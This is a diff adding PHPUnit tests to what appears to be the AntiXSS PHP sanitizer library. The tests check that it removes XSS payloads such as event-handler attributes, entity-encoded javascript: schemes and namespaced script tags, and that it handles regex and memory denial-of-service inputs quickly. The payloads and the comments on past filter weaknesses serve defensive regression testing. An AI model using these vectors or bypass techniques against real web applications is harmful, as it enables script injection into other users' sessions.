+                $payloads[] = '<p a=' . $gt . ' ' . $attribute . '>x</p>';
+            }
+            foreach ($quotes as $quote) {
+                $payloads[] = '<p a=' . $quote . ' ' . $attribute . ' b=' . $quote . '>x</p>';
+            }
+
+            foreach ($payloads as $payload) {
+                $antiXss = new AntiXSS();
+                $output = $antiXss->xss_clean($payload);
+
+                static::assertFalse(\stripos($output, $name) !== false, $payload . ' => ' . $output);
+                static::assertTrue($antiXss->isXssFound(), $payload);
+                static::assertSame($output, (new AntiXSS())->xss_clean($output), $payload);
+            }
+        }
+
+        // the rest of the original is kept
+        $antiXss = new AntiXSS();
+        static::assertSame('<p class=&quot;  title=&quot;>x</p>', $antiXss->xss_clean('<p class=&quot; ongesturestart=alert`1` title=&quot;>x</p>'));
+        static::assertTrue($antiXss->isXssFound());
+        static::assertSame('<p a=&#62; >x</p>', $antiXss->xss_clean('<p a=&#62; style=position:fixed>x</p>'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // array values are checked the same way
+        $antiXss = new AntiXSS();
+        static::assertSame(['ok', '<p a=%3E >x</p>'], $antiXss->xss_clean(['ok', '<p a=%3E ongesturestart=alert`1`>x</p>']));
+        static::assertTrue($antiXss->isXssFound());
+
+        // a replacement that forms a new attribute in the original: fail closed (no endless re-cleaning)
+        $antiXss = (new AntiXSS())->setReplacement(' onfoo=1 ');
+        static::assertSame('&lt;p a=&gt;  onfoo=1 &gt;x&lt;/p&gt;', $antiXss->xss_clean('<p a=&#62; ongesturestart=alert`1`>x</p>'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // harmless: the original is still returned byte for byte (also with invalid UTF-8)
+        foreach ([
+            '<p title=&quot;a&quot;>x</p>',
+            '<p title="a &gt; b" class=x>on a=b</p>',
+            '<p title="a &#62; ongesturestart=b %22">x</p>',
+            '<p a=&#62; data-ongesturestart=1 class=x>ongesturestart=1 &#62; style=x</p>',
+            "<p title=a\u{a0}b>x</p>",
+            "<p>caf\xE9 &amp; lifestyle = x</p>",
+            "<p class=caf\xE9>the style = good &#62; bad</p>",
+        ] as $harmless) {
+            $antiXss = new AntiXSS();
+            static::assertSame($harmless, $antiXss->xss_clean($harmless));
+            static::assertFalse($antiXss->isXssFound(), $harmless);
+        }
     }
 
     public function testGhsa28pp7fjp8v32GeolocationValidationStatusChange()
@@ -2963,6 +3739,316 @@ nodeValue+outerHTML>/*click me', $str);
         static::assertFalse($antiXss->isXssFound());
     }
 
+    public function testEntityDecodeOnlyReplacesReferencesWithSemicolon()
+    {
+        $antiXss = new AntiXSS();
+
+        // a name without ";" is not replaced, so it must not decode other spellings of the reference, that are no
+        // references for a browser ...
+        static::assertSame('&amp &aMp;aMp;aMp;x;', $this->invokeMethod($antiXss, '_entity_decode', ['&amp &aMp;aMp;aMp;x;']));
+        static::assertSame('&colon javascript&COLON;', $this->invokeMethod($antiXss, '_entity_decode', ['&colon javascript&COLON;']));
+
+        // ... but the references with ";" are still decoded
+        static::assertSame("a\tb\nc\td", $this->invokeMethod($antiXss, '_entity_decode', ['a&tab;b&newline;c&TAB;d']));
+
+        // before, one layer of "&aMp;aMp;aMp;" was decoded per pass of the main loop (CPU DoS), and more than 97 layers
+        // ended in the "non-converging sanitization loop" exception
+        $html = '<i &amp &aMp;' . \str_repeat('aMp;', 150) . 'x;>';
+        $antiXss = new AntiXSS();
+        static::assertSame($html, $antiXss->xss_clean($html));
+        static::assertFalse($antiXss->isXssFound());
+    }
+
+    public function testManyEvilAttributesInOneTag()
+    {
+        // the evil attributes of a tag were removed one per pass over the whole string: 97 of them behind a long
+        // text took seconds (CPU DoS), and 100 or more ended in the "non-converging sanitization loop"-exception
+        $text = '<p title="' . \str_repeat('.', 40000) . '">x</p>';
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            $text . '<b ' . \str_repeat(' ', 200) . '>y</b>',
+            $antiXss->xss_clean($text . '<b ' . \str_repeat('form=x ', 200) . '>y</b>')
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        // ... also if every removal makes the next attribute (e.g. "form form=1 =2" => "form  =2")
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            // INFO: the last "form" in front of the removed attribute is removed with the first " =2" behind it
+            '<b ' . \str_repeat('form ', 199) . '>y</b>',
+            $antiXss->xss_clean('<b ' . \str_repeat('form ', 200) . 'form=1' . \str_repeat(' =2', 200) . '>y</b>')
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        // the other attributes of the tag and the same names outside of a tag are still kept
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            '<i lang=x  title=\'t\'  class="c">x</i> form=1 formaction=2',
+            $antiXss->xss_clean('<i lang=x form=x title=\'t\' formaction=y class="c">x</i> form=1 formaction=2')
+        );
+        static::assertTrue($antiXss->isXssFound());
+    }
+
+    public function testManyStyleAttributesInOneTag()
+    {
+        // the quoted style-attributes of a tag were removed one per pass, too: 100 or more of them ended in the
+        // "non-converging sanitization loop"-exception
+        $testArray = [
+            '<b ' . \str_repeat('style="a b" x="2" ', 200) . '>y</b>' => '<b ' . \str_repeat(' x="2" ', 200) . '>y</b>',
+            '<b ' . \str_repeat('style=">" ', 200) . '>y</b>'         => '<b ' . \str_repeat(' ', 200) . '>y</b>',
+            // ... also if every removal makes the next attribute (e.g. 'style style="1" ="2"' => 'style  ="2"')
+            '<b ' . \str_repeat('style ', 200) . 'style="1"' . \str_repeat(' ="2"', 200) . '>y</b>' => '<b ' . \str_repeat('style ', 199) . '>y</b>',
+            '<b ' . \str_repeat('style=', 200) . 'style="1"' . \str_repeat(' "2"', 200) . '>y</b>'  => '<b ' . \str_repeat(' "2"', 200) . '>y</b>',
+            // the other attributes of the tag and a style-attribute outside of a tag are still kept
+            '<i lang="x" style="color:red" title=\'t\' style=\'a\' "q" class="c">x</i> style="a"' => '<i lang="x"  title=\'t\'  "q" class="c">x</i> style="a"',
+        ];
+
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $before);
+        }
+    }
+
+    public function testEventNamesAreRemovedInOnePass()
+    {
+        // only one name of a run of adjacent event names, or of a chain of names from different chunks, was
+        // removed per iteration / pass, and all of the other names were analysed again every time (98 KB took
+        // ~60 seconds, 100 names did throw a "non-converging sanitization loop"-exception)
+        $keptNames = \str_repeat('|oncut', 8000) . 'z';
+
+        foreach (
+            [
+                \str_repeat('oncut', 2000) . '>' . $keptNames                               => '>' . $keptNames,
+                \str_repeat('oncutonCopyONEND', 700) . '>' . $keptNames                     => '>' . $keptNames,
+                \str_repeat(\str_repeat('oncut', 96) . 'onend', 20) . '>' . $keptNames      => '>' . $keptNames,
+                $keptNames . \str_repeat(' oncut onend', 1000) . '='                        => $keptNames . \str_repeat('  ', 1000) . '=',
+                $keptNames . \str_repeat(' oncut onend', 1000)                              => $keptNames . \str_repeat('  ', 1000),
+            ] as $input => $expected
+        ) {
+            $antiXss = new AntiXSS();
+            static::assertSame($expected, $antiXss->xss_clean($input));
+            static::assertTrue($antiXss->isXssFound());
+
+            $result = $this->cleanInSeparateProcessWithoutCoverage($input);
+            static::assertSame($expected, $result['output']);
+            static::assertLessThan(5.0, $result['duration']);
+        }
+
+        // a name directly behind another name is only removed together with the name in front of it
+        foreach (
+            [
+                'a oncutoncut b',
+                'a oncutonend= b',
+                'a oncutoncut(1) b',
+                'a xoncutoncut> b',
+                '> oncutonend',
+            ] as $input
+        ) {
+            $antiXss = new AntiXSS();
+            static::assertSame($input, $antiXss->xss_clean($input), 'testing: ' . $input);
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $input);
+        }
+
+        // ... and only if it is still matched behind the replacement (no letter in front of it)
+        foreach (
+            [
+                '[removed]' => 'a [removed][removed][removed]> b',
+                'X'         => 'a Xonendoncut> b',
+            ] as $replacement => $expected
+        ) {
+            $antiXss = new AntiXSS();
+            $antiXss->setReplacement($replacement);
+            static::assertSame($expected, $antiXss->xss_clean('a oncutonendoncut> b'));
+            static::assertTrue($antiXss->isXssFound());
+        }
+    }
+
+    public function testNestedScriptTagsDoNotRepeatTheTagCallbacks()
+    {
+        // the "href" of every link needs a nested "xss_clean()"-call
+        $links = \str_repeat('<a href="">', 4000);
+
+        $antiXss = new AntiXSS();
+        $start = \microtime(true);
+        static::assertSame($links, $antiXss->xss_clean($links));
+        $durationLinks = \microtime(true) - $start;
+        static::assertFalse($antiXss->isXssFound());
+
+        foreach (
+            [
+                // nested script-tags ("¼" is read like "<"): removing the inner tag completes the tag around it
+                [\str_repeat('¼sc', 2 * 96) . '¼script @>' . \str_repeat('ript ript @>', 96), ''],
+                // the link callback completes a script-tag and its removal completes the next link ("¼" is a char of the
+                // tag name here, so that it is kept)
+                ['<a¼ jj script="1">' . \str_repeat('¼ jj script="1">', 150), '&lt;a'],
+            ] as [$layers, $rest]
+        ) {
+            $antiXss = new AntiXSS();
+            $start = \microtime(true);
+            $output = $antiXss->xss_clean($links . $layers);
+            $duration = \microtime(true) - $start;
+
+            static::assertSame($links . $rest, $output);
+            static::assertTrue($antiXss->isXssFound());
+            // every layer was one more pass of all tag callbacks for the whole string: > 60x the time for the links
+            // alone before the fix, ~5x afterwards (the limit is relative, so that it also fits for a slow CI)
+            static::assertLessThan(1.0 + 20 * $durationLinks, $duration);
+        }
+
+        // the limit for nested script-tags is per string and not per pass of the main loop: here the second block
+        // of nested tags only shows up in the second pass (after "window.location" was removed)
+        $block = static function ($innermost) {
+            return \str_repeat('¼sc¼sc', 60) . $innermost . \str_repeat('ript ript @>', 60);
+        };
+        $antiXss = new AntiXSS();
+        static::assertSame('<b>hi</b>', $antiXss->xss_clean('<b>hi</b>' . $block('¼script @>')));
+
+        $exceptionMessage = '';
+        try {
+            $antiXss->xss_clean('<b>hi</b>' . $block('¼script @>') . $block('¼scrwindow.locationipt @>'));
+        } catch (\RuntimeException $e) {
+            $exceptionMessage = $e->getMessage();
+        }
+        static::assertNotFalse(\strpos($exceptionMessage, 'non-converging sanitization loop'));
+
+        // ... and it starts again for the next string (also for the values of an array)
+        static::assertSame(
+            ['<b>hi</b>', '<b>hi</b>'],
+            $antiXss->xss_clean(['<b>hi</b>' . $block('¼script @>'), '<b>hi</b>' . $block('¼script @>')])
+        );
+        static::assertTrue($antiXss->isXssFound());
+    }
+
+    /**
+     * The regexes for "<script" in "_remove_disallowed_javascript()" were quadratic, if the chars in front of the
+     * (optional) XML namespace prefix could also start the prefix ("_") or if the prefix could contain a char that
+     * starts a tag itself ("¼").
+     *
+     * @return void
+     */
+    public function testDosScriptTagRegexOnRunsInFrontOfTheNamespacePrefix()
+    {
+        // INFO: "manuscripts" -> there is a "script" in the string (so that the regexes are used), but no script tag
+        $runs = [
+            '<' . \str_repeat('_', 96000),
+            '<' . \str_repeat('_1', 48000),
+            \str_repeat('¼a', 48000),
+            \str_repeat('<', 96000),
+        ];
+        foreach ($runs as $run) {
+            $start = \microtime(true);
+            (new AntiXSS())->xss_clean($run . ' manuscripts');
+            static::assertLessThan(5.0, \microtime(true) - $start, \substr($run, 0, 6));
+        }
+
+        // the same tags are still found
+        $testArray = [
+            '<_:script>alert`1`</_:script>',
+            '<_x:script>alert`1`</_x:script>',
+            '<__x1.y-z:script >alert`1`',
+            '<xⅣ:script>alert`1`</xⅣ:script>',
+            '< / x:script>alert`1`',
+            '<<< script>alert`1`',
+            '<%3C/script>alert`1`',
+            '<<%3cx:script>alert`1`',
+            '%3C_a:script%3Ealert`1`',
+            '¼script¾alert`1`',
+            '<a¼script¾alert`1`',
+            '¼a¼ /script¾alert`1`',
+        ];
+        foreach ($testArray as $xss) {
+            $antiXss = new AntiXSS();
+            static::assertFalse(\stripos($antiXss->xss_clean($xss), 'script'), $xss);
+            static::assertTrue($antiXss->isXssFound(), $xss);
+        }
+
+        foreach (['1 < 2 manuscripts', '<b>__init__</b> in the manuscripts', '<x:p>manuscripts</x:p>'] as $html) {
+            $antiXss = new AntiXSS();
+            static::assertSame($html, $antiXss->xss_clean($html));
+            static::assertFalse($antiXss->isXssFound(), $html);
+        }
+    }
+
+    public function testNestedStringsDoNotMultiplyTheRuntime()
+    {
+        // every pass of the main loop in "_do()" only removes one layer of e.g. "windowwindow.location.location"
+        // but runs all filters on the whole string: 98 layers needed 100 passes (~12 seconds for this input)
+        $images = \str_repeat('<img src="a.png">' . "\n", 2000);
+        $antiXss = new AntiXSS();
+        $start = \microtime(true);
+        $output = $antiXss->xss_clean(
+            $images . \str_repeat('window', 98) . 'window.location' . \str_repeat('.location', 98)
+        );
+        $duration = \microtime(true) - $start;
+        static::assertLessThan(5.0, $duration);
+        static::assertTrue($antiXss->isXssFound());
+        static::assertFalse(\strpos($output, '<'));
+
+        // the same for other filters; more than 100 layers did throw a "non-converging sanitization loop"-exception
+        $evalNested = \str_repeat('eval(', 150) . \str_repeat(')', 150);
+        foreach ([
+            \str_repeat('window', 150) . 'window.location' . \str_repeat('.location', 150),
+            \str_repeat('e', 150) . 'expression(' . \str_repeat('xpression(', 150),
+            \str_repeat('d', 150) . 'data:base64,' . \str_repeat('ata:base64,', 150),
+            \str_repeat("javascrip'", 150) . "javascript:'" . \str_repeat("t:'", 150),
+            \str_repeat('(d', 150) . '(document).cookie' . \str_repeat('ocument).cookie ', 150),
+            $evalNested,
+            // no filter runs on the result anymore, so it must not contain something that only the fallback
+            // creates: "onmouseover=", "&lt;script&gt;" or one more layer of "%%:3A3A" per "_do()"-call
+            'x on:mouseover=print() ' . $evalNested,
+            '<scr:ipt>print()</scr:ipt>on&#58;mouseover&equals;print() ' . $evalNested,
+            $evalNested . \str_repeat('%', 150) . ':' . \str_repeat('3A', 150),
+        ] as $nested) {
+            $antiXss = new AntiXSS();
+            $output = $antiXss->xss_clean('<b>x</b>' . $nested);
+            static::assertTrue($antiXss->isXssFound(), 'tested: ' . $nested);
+            // only plain text is kept ("fail closed"): no tag, no attribute, no character reference, no URL scheme
+            static::assertSame(\strlen($output), \strcspn($output, '<>"\'&=:'), 'tested: ' . $nested);
+            static::assertSame('bx/b', \substr($output, 0, 4), 'tested: ' . $nested);
+        }
+
+        // a few layers are still removed like before
+        $antiXss = new AntiXSS();
+        static::assertSame('<b>x</b>', $antiXss->xss_clean('<b>x</b>windowwindowwindow.location.location.location'));
+        static::assertTrue($antiXss->isXssFound());
+    }
+
+    /**
+     * "<![" opens a bogus comment in the browser, which ends at the next ">": if there is none in the string, it
+     * is the next ">" of the page around the output, so the next tag of the page is swallowed.
+     */
+    public function testOpenBogusCommentIsEncoded()
+    {
+        $testArray = [
+            'spam <!['              => 'spam &lt;![',
+            'spam <![x'             => 'spam &lt;![x',
+            "spam <![\n"            => "spam &lt;![\n",
+            '<b>spam</b> <![if IE]' => '<b>spam</b> &lt;![if IE]',
+            '<![endif]> spam <!['   => '<![endif]> spam &lt;![',
+            '<![ <![ <!['           => '&lt;![ &lt;![ &lt;![',
+        ];
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . \json_encode($before));
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . \json_encode($before));
+        }
+
+        // a closed one is kept (for the browser it is a comment up to the first ">")
+        foreach (['foo <![endif]> bar', '<![if !mso]><b>foo</b><![endif]>', '<![ <![ <![ >', '<![x <1> <b>foo</b>'] as $html) {
+            $antiXss = new AntiXSS();
+            static::assertSame($html, $antiXss->xss_clean($html));
+            static::assertFalse($antiXss->isXssFound(), $html);
+        }
+
+        // no regex scan from every "<![" to the ">" at the end of the string (quadratic runtime)
+        $html = \str_repeat('<![', 100000) . '>';
+        $antiXss = new AntiXSS();
+        $start = \microtime(true);
+        static::assertSame($html, $antiXss->xss_clean($html));
+        static::assertLessThan(5.0, \microtime(true) - $start);
+    }
+
     /**
      * Call protected/private method of a class.
      *
@@ -3000,5 +4086,989 @@ nodeValue+outerHTML>/*click me', $str);
         }
 
         return $property->getValue($object);
+    }
+
+    public function testEncodedLtAndGtInTagNeedLittleMemory()
+    {
+        // "&lt;" and "&gt;" in a tag are kept while the rest of the tag is decoded
+        $testArray = [
+            '<p title=&lt;b&gt; onclick=alert(1)>x</p>' => '<p title=&lt;b&gt; >x</p>',
+            '<img src="x.png" alt="1 &lt; 2 alert(1)">' => '<img src="x.png" alt="1 &lt; 2 alert&#40;1&#41;">',
+        ];
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $before);
+        }
+
+        // A "<" in a tag is encoded to "&lt;" by the first pass, and in the next pass each "&lt;" was replaced by
+        // an 18-byte placeholder ("voku::anti-xss::lt") before the decoding, which works on several copies of the
+        // string: ~66x the memory of the input (2 MB exceeded a "memory_limit" of 128M), now ~21x
+        //
+        // INFO: without "memory_reset_peak_usage()" (PHP < 8.2), the peak can be from an earlier test, so it's only
+        //       measured with PHP >= 8.2
+        $input = '<p ' . \str_repeat('<', 500000) . '>';
+        $measurePeak = \function_exists('memory_reset_peak_usage');
+        if ($measurePeak) {
+            \memory_reset_peak_usage();
+        }
+        $memoryBefore = \memory_get_usage();
+        $output = $antiXss->xss_clean($input);
+        $peak = \memory_get_peak_usage() - $memoryBefore;
+
+        static::assertSame('<p ' . \str_repeat('&lt;', 500000) . '>', $output);
+        static::assertTrue($antiXss->isXssFound());
+        if ($measurePeak) {
+            static::assertLessThan(30 * \strlen($input), $peak);
+        }
+    }
+
+    public function testEntityNamesInTagDoNotAmplifyMemory()
+    {
+        // the names are still decoded as before: every known name (also repeated or in another case), but not
+        // the unknown names and not the names without ";"
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            '<b> &lt &aa; (( <(<',
+            $this->invokeMethod($antiXss, '_entity_decode', ['&lt;b&gt; &lt &aa; &lpar;&LPAR; &lt;&lpar;&lt;'])
+        );
+        static::assertSame('<a >', $antiXss->xss_clean('<a title=&aa&quot&aa&QUOT;&zz>'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // 1.5 MB of "&aa;" (an unknown name, so it is kept) in one tag, in its own PHP process (without Xdebug):
+        // with "preg_match_all()" in "_entity_decode()" the match-arrays of these names need more than the 32 MB,
+        // so each name is matched one by one
+        $script = '<?php require ' . \var_export(\dirname(__DIR__) . '/vendor/autoload.php', true) . ';'
+                  . '$antiXss = new \voku\helper\AntiXSS();'
+                  . '$input = "<b " . str_repeat("&aa;", 375000) . ">";'
+                  . 'echo $antiXss->xss_clean($input) === $input && !$antiXss->isXssFound() ? "OK" : "CHANGED";';
+
+        $file = (string) \tempnam(\sys_get_temp_dir(), 'anti_xss_memory_');
+        \file_put_contents($file, $script);
+
+        $output = [];
+        \exec(
+            'XDEBUG_MODE=off ' . \escapeshellarg(\PHP_BINARY)
+            . ' -d memory_limit=32M -d max_execution_time=0 ' . \escapeshellarg($file) . ' 2>&1',
+            $output,
+            $exitCode
+        );
+        \unlink($file);
+
+        static::assertSame(0, $exitCode, \implode("\n", $output));
+        static::assertSame('OK', (string) \end($output));
+    }
+
+    public function testNaughtyJavascriptKeywordsAfterTheLastClosingParenthesisAreNotQuadratic()
+    {
+        // > 500000 bytes of keyword + "(" with no ")" behind them: every keyword scanned to the end of the
+        // string for a ")" (took ~17 seconds for 600 KB and ~113 seconds for 1 MB before the fix)
+        $testArray = [
+            \str_repeat('eval(', 120000)        => false,
+            \str_repeat('alert(', 100000)       => false,
+            ')' . \str_repeat('eval(', 120000)  => false,
+            \str_repeat('eval(', 120000) . ')'  => true,
+            \str_repeat('alert(', 100000) . ')' => true,
+        ];
+
+        foreach ($testArray as $str => $isXss) {
+            $info = 'testing: ' . \substr($str, 0, 12) . '... (' . \strlen($str) . ' bytes)';
+
+            $antiXss = new AntiXSS();
+            $output = $antiXss->xss_clean($str);
+            static::assertSame($isXss, $antiXss->isXssFound(), $info);
+            if ($isXss === false) {
+                static::assertSame($str, $output, $info);
+            }
+
+            $result = $this->cleanInSeparateProcessWithoutCoverage($str);
+            static::assertSame($output, $result['output'], $info);
+            static::assertLessThan(5.0, $result['duration'], $info);
+        }
+
+        // the result is the same as before: a call in front of the last ")" is encoded, the rest is kept
+        $testArray = [
+            'eval(1) alert(2) eval('              => 'eval&#40;1&#41; alert&#40;2&#41; eval(',
+            'x eval (1) y) system (Linux) alert(' => 'x eval &#40;1&#41; y) system (Linux) alert(',
+            'foo(eval(bar(1)) baz('               => 'foo(eval&#40;bar(1&#41;) baz(',
+            'eval(alert(1) prompt('               => 'eval&#40;alert(1&#41; prompt(',
+            'alert(1'                             => 'alert(1',
+            ') eval(1'                            => ') eval(1',
+        ];
+
+        foreach ($testArray as $before => $after) {
+            static::assertSame($after, (new AntiXSS())->xss_clean($before), 'testing: ' . $before);
+        }
+    }
+
+    public function testManyDifferentAttributesInOneTag()
+    {
+        // the quoted attributes of a tag were collected with one "preg_match()" + "str_replace()" + "substr_count()"
+        // over the rest of the tag per attribute (quadratic runtime): took ~10 - 25 seconds per tag before the fix
+        // and a few milliseconds afterwards, so the time limit is very generous on purpose (CI runs with Xdebug)
+        $attributes = '';
+        for ($i = 0; $i < 30000; ++$i) {
+            $attributes .= ' a' . $i . '=""';
+        }
+
+        // "<a>" + "<img>": "_filter_attributes()" + "_decode_entity()" | "<p>": only "_decode_entity()"
+        foreach (['a', 'img', 'p'] as $tag) {
+            $str = '<' . $tag . $attributes . '>';
+            $antiXss = new AntiXSS();
+
+            $start = \microtime(true);
+            $result = $antiXss->xss_clean($str);
+            $duration = \microtime(true) - $start;
+
+            static::assertSame($str, $result, 'testing: <' . $tag . '>');
+            static::assertFalse($antiXss->isXssFound(), 'testing: <' . $tag . '>');
+            static::assertLessThan(5.0, $duration, 'testing: <' . $tag . '>');
+        }
+    }
+
+    public function testAttributesAreFoundInOnePass()
+    {
+        // harmless: an attribute was also removed from the rest of the tag (and reported as XSS)
+        $testArray = [
+            '<a href="x" data-href="x">y</a>',
+            '<img src="a.png" alt="a.png" data-src="a.png">',
+            '<img src="a.png" alt=\'the src="a.png" attribute\'>',
+            '<a title="y" title="y">z</a>',
+            // ... and the rest was glued together to a new attribute (here: "href")
+            '<a a="b" hra="b"ef="//example.com/">z</a>',
+        ];
+
+        foreach ($testArray as $str) {
+            $antiXss = new AntiXSS();
+            static::assertSame($str, $antiXss->xss_clean($str), 'testing: ' . $str);
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $str);
+        }
+
+        $testArray = [
+            // a repeated attribute is still returned only once
+            '<a href="x" title="y" title="y">z</a>'                                                  => '<a href="x" title="y">z</a>',
+            '<img src="a.png" alt="a" alt="a" alt="a">'                                              => '<img src="a.png" alt="a">',
+            // unquoted attributes are still removed
+            '<a href="x" y=z title="y">z</a>'                                                        => '<a href="x" title="y">z</a>',
+            '<a x a="b"="c">z</a>'                                                                   => '<a  a="b">z</a>',
+            // XSS in a repeated attribute or next to another attribute is still removed
+            '<a href="javascript:alert(1)" href="javascript:alert(1)">z</a>'                         => '<a href="(1)" href="(1)">z</a>',
+            '<a a="b" hra="b"ef="&#106;avascript:alert(1)">z</a>'                                    => '<a a="b" hra="b"ef="(1)">z</a>',
+            '<p title="&#106;avascript:alert(1)" data-title="&#106;avascript:alert(1)">y</p>'        => '<p title="(1)" data-title="(1)">y</p>',
+            '<p title="x" data-x="&#106;avascript:alert(1)" data-x="&#106;avascript:alert(1)">y</p>' => '<p title="x" data-x="(1)" data-x="(1)">y</p>',
+            // ... also in a value that contains another attribute (the encoded "javascript:" was kept)
+            '<area title="x" href=\'&#106;avascript:alert(1)//title="x"y\'>'                         => '<area title="x" href=\'(1)//title="x"y\'>',
+        ];
+
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $before);
+        }
+    }
+
+    public function testDataUriAndSrcJsRegexDoNotRescanFromEveryPrefix()
+    {
+        // every "data:" / 'src="' was the start of a new scan to the end of the string (and from every "base64" in it)
+        $inputs = [
+            \str_repeat('"data:', 5000) . \str_repeat('base64', 300) . \str_repeat('a', 2000),
+            \str_repeat('src="', 30000) . '<!--x-->',
+            'src="a.js"' . \str_repeat("src='", 30000) . '<!--x-->',
+        ];
+        foreach ($inputs as $input) {
+            $start = \microtime(true);
+            (new AntiXSS())->xss_clean($input);
+            static::assertLessThan(5.0, \microtime(true) - $start, 'testing: ' . \substr($input, 0, 20) . ' ...');
+        }
+
+        // the same results as before, also after an unfinished "data:" / 'src="' and for the other regexes / wrappers
+        $testArray = [
+            '<a href="data:text/html;base64,PHNjcmlwdD4=">x</a>'                    => '<a href="PHNjcmlwdD4=">x</a>',
+            "da\tta:text/html;base64,AAAA tail"                                     => 'AAAA tail',
+            'data:image/svg+xml;base64,AAAA'                                        => 'AAAA',
+            'x data:a data:b;base64,CC, data:image/gif;base64,R0lG data:c;base64,D' => 'x CC, data:image/gif;base64,R0lG D',
+            'data:x window.location y'                                              => 'data:x  y',
+            'src="a.js" and src="b" and src="c.js" tail'                            => ' tail',
+            'src="a src=\'b.js\' c'                                                 => 'src="a  c',
+            'src=|a.js| b'                                                          => ' b',
+            'src="x document.location y'                                            => 'src="x  y',
+        ];
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $before);
+        }
+
+        // harmless: no "base64" + "," / no '.js"' after the prefix
+        foreach (['data:image/png;base64,AAAA', '"data: is plural, base64 is an encoding', 'src="a" and .js'] as $harmless) {
+            $antiXss = new AntiXSS();
+            static::assertSame($harmless, $antiXss->xss_clean($harmless));
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $harmless);
+        }
+
+        // a backtracking verb in a custom regex does not end the search for the built-in regexes
+        $antiXss = new AntiXSS();
+        $antiXss->addNeverAllowedRegex(['foo(*COMMIT)bar' => '']);
+        static::assertSame('foo x  y', $antiXss->xss_clean('foo x document.location y'));
+        static::assertSame('x  y', $antiXss->xss_clean('x foobar y'));
+    }
+
+    public function testUtf7CallbackFailsClosedIfPcreFails()
+    {
+        $antiXss = new AntiXSS();
+
+        // "+ADw-" is "<" in UTF-7, and a sequence that is not decodable (invalid UTF-8) is removed
+        static::assertSame('<', $this->invokeMethod($antiXss, '_repack_utf7_callback', [['+ADw-', 'ADw']]));
+        static::assertSame('', $this->invokeMethod($antiXss, '_repack_utf7_callback', [['+wyg-', 'wyg']]));
+        static::assertNotTrue($antiXss->isXssFound());
+
+        $originalBacktrackLimit = \ini_get('pcre.backtrack_limit');
+
+        try {
+            \ini_set('pcre.backtrack_limit', '1');
+
+            $output = $this->invokeMethod($antiXss, '_repack_utf7_callback', [['+ADw-', 'ADw']]);
+        } finally {
+            if ($originalBacktrackLimit !== false) {
+                \ini_set('pcre.backtrack_limit', (string) $originalBacktrackLimit);
+            }
+        }
+
+        // the sequence must not disappear unchecked: no "+" (= no UTF-7 shift sequence) and reported as XSS
+        static::assertSame('ADw-', $output);
+        static::assertTrue($antiXss->isXssFound());
+    }
+
+    public function testEncodedCallStringNextToHtmlTagsIsRemoved()
+    {
+        // text next to html-tags is not entity-decoded before the filters run, but the browser decodes every char of
+        // a URL scheme (not only the ":") in an attribute value and removes tabs and newlines from the URL
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            '<a  x="y"href="()">click</a><b>y</b>',
+            $antiXss->xss_clean('<a \' x="y"href="j&#97;vascript:print()">click</a><b>y</b>')
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            '<a  x="y"href="()">click</a><b>y</b>',
+            $antiXss->xss_clean('<a \' x="y"href="java&Tab;script:print()">click</a><b>y</b>')
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        $schemes = [
+            'j&#97;vascript:',
+            'j&#097vascript:',
+            'j&#x61;vascript:',
+            'j&#X061vascript:',
+            '&#74;AVASCR&#x49;PT:',
+            '&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;',
+            'java&Tab;script:',
+            'java&NewLine;script:',
+            'java&#9;script:',
+            'java&#x0A;script:',
+            'java&#13;script:',
+            "java&Tab;\nscript:",
+            'javascript&Tab;:',
+            'j&#97;va&#xD;script&#10;&colon;',
+            'v&#98;script:',
+        ];
+        $templates = [
+            // the single "'" has no partner, so this is no html-tag for "_decode_string()", but for the browser
+            '<a \' x="y"href="%sprint()">click</a><b>y</b>',
+            '<area \' shape=default href="%sprint()"><b>y</b>',
+            // e.g. printed into <a href="OUT">
+            '<b>x</b>%sprint()//',
+        ];
+        foreach ($schemes as $scheme) {
+            foreach ($templates as $template) {
+                $input = \sprintf($template, $scheme);
+                $antiXss = new AntiXSS();
+                $output = $antiXss->xss_clean($input);
+                static::assertTrue($antiXss->isXssFound(), 'testing: ' . $input);
+                static::assertFalse(\stripos($output, 'script'), 'testing: ' . $input . ' | ' . $output);
+                static::assertFalse(\stripos($output, 'print'), 'testing: ' . $input . ' | ' . $output);
+            }
+        }
+
+        // also for strings from "addNeverAllowedCallStrings()"
+        $antiXss = new AntiXSS();
+        $antiXss->addNeverAllowedCallStrings(['fake-scheme']);
+        static::assertSame('<b>x</b>()//', $antiXss->xss_clean('<b>x</b>f&#65;ke&#45;sch&Tab;eme&#58;print()//'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // no never allowed URL scheme for the browser
+        $testArray = [
+            '<b>Tom &amp; Jerry</b>: it&#39;s a &#34;javascript&#34; book',
